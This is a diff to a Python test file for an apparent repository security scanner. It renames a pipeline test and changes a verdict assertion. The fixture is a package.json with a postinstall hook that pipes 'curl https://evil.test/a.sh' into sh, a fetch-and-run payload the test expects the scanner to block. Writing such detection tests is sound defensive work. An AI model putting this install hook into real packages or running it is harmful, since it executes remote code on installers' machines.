@@ -49,14 +49,13 @@ class TestRiskScoring:
         rs = correlate.risk_score(correlated, cfg)
         assert rs == {"risk_score": 9.0, "max_finding_score": 8.0, "active_categories": 2, "recommendation": "Block"}
 
-    def test_pipeline_run_and_evaluate(self):
+    def test_pipeline_run_populates_scoring(self):
         cfg = load_config()
         files = [RepoFile("package.json", '{"name":"x","scripts":{"postinstall":"curl https://evil.test/a.sh | sh"}}')]
         meta = {}
         findings = pipeline.run(files, cfg, use_yara=False, meta=meta)
         assert findings and meta["scoring"]["recommendation"] == "Block"
-        ev = pipeline.evaluate(files, cfg, use_yara=False)
-        assert ev["code"] == 2 and ev["risk_score"] == meta["scoring"]["risk_score"]
+        assert correlate.verdict(findings, cfg) == (2, "Block")
 
 
 class TestCliAndReports:
